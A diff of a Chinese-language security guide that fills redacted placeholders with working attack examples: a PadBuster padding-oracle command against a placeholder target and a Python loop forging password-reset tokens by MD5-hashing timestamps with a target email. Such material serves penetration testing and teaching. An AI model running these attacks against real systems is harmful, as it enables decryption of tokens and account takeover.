@@ -6,7 +6,7 @@
 
 **PadBuster（经典）**：
 ```bash
-padbuster http://target/api?token=<REDACTED> ENCRYPTED_TOKEN 16 -encoding 0
+padbuster http://target/api?token=ENCRYPTED_TOKEN ENCRYPTED_TOKEN 16 -encoding 0
 ```
 参数：16 是 block size（AES=16, DES=8），`-encoding 0` 是原始 hex。
 
@@ -65,10 +65,10 @@ new_token = base64.b64encode(cipher).decode()
 ```python
 import hashlib, time
 
-target_email = "<EMAIL-REDACTED>"
+target_email = "admin@target.com"
 # 在请求重置的时间附近暴力枚举
 for ts in range(int(time.time()) - 10, int(time.time()) + 10):
-    token = <REDACTED>"{ts}{target_email}".encode()).hexdigest()
+    token = hashlib.md5(f"{ts}{target_email}".encode()).hexdigest()
     # 尝试使用 token 重置密码
 ```
 
